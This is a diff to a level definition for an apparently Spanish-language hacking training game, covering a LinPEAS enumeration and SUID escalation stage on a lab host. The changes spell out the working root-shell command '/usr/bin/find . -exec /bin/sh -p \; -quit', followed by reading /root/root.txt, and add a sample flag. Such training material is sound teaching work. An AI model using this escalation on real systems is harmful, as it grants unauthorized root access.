@@ -9,14 +9,14 @@ titulo_ui = "NIVEL 3"
 fase = 3
 nombre_fase = "LINPEAS + SUID"
 host_objetivo = "lab.target.htb"
-briefing = "La web shell te da ejecución como www-data. Ejecuta LinPEAS para enumerar el sistema y busca binarios con el bit SUID para escalar a root."
-objetivo = "Explota el binario SUID [b]/usr/bin/find[/b] para obtener una shell de root y captura la flag."
-pistas = Array[String](["LinPEAS marca /usr/bin/find como SUID de root.", "find puede ejecutar comandos con -exec /bin/sh -p.", "Usa -quit para cerrar find y quedarte en la shell elevada."])
+briefing = "La sesión remota se ejecuta como www-data. Enumera el sistema con LinPEAS, identifica el binario SUID de root y lanza una shell privilegiada con preservación de privilegios."
+objetivo = "Ejecuta [b]./linpeas.sh --fast[/b], comprueba [b]/usr/bin/find[/b] y lanza [b]/usr/bin/find . -exec /bin/sh -p \\; -quit[/b]. Después lee [b]cat /root/root.txt[/b] para capturar la flag."
+pistas = Array[String](["Paso 1: pulsa la ficha ./linpeas.sh --fast y localiza la sección SUID binaries.", "Paso 2: find es propiedad de root y tiene el bit SUID activo.", "Paso 3: usa find . -exec /bin/sh -p \\; -quit para conservar los privilegios de root."])
 usuario_inicial = "www-data"
 binario_vulnerable = "/usr/bin/find"
-lineas_linpeas = Array[String](["[color=#ffb020]SUID binaries:[/color]", "/usr/bin/find", "/usr/bin/passwd", "/usr/bin/sudo", "[color=#39ff88][+] /usr/bin/find is SUID root and executable by www-data[/color]"])
-comandos_explotacion = Array[String](["/usr/bin/find . -exec /bin/sh -p \\; -quit"])
-tokens_comando = Array[String](["/usr/bin/find", ".", "-exec", "/bin/sh", "-p", "\\;", "-quit"])
+lineas_linpeas = Array[String](["[color=#6b8199]Reporte generado el 2026-11-26 · host lab.target.htb[/color]", "[color=#ffb020]SUID binaries:[/color]", "/usr/bin/find  owner=root  mode=-rwsr-xr-x", "/usr/bin/passwd  owner=root", "/usr/bin/sudo  owner=root", "[color=#39ff88][+] /usr/bin/find es SUID root y ejecutable por www-data[/color]", "[color=#6b8199]GTFOBins: find . -exec /bin/sh -p \\; -quit[/color]"])
+comandos_explotacion = Array[String](["/usr/bin/find . -exec /bin/sh -p \\; -quit", "find . -exec /bin/sh -p \\; -quit"])
+tokens_comando = Array[String](["/usr/bin/find", ".", "-exec", "/bin/sh", "-p", "\\;", "-quit", "cat /root/root.txt"])
 flag_root = "FLAG{r00t_0wn3d_via_suid_find}"
 tiempo_limite = 180.0
 puntos_por_acierto = 300
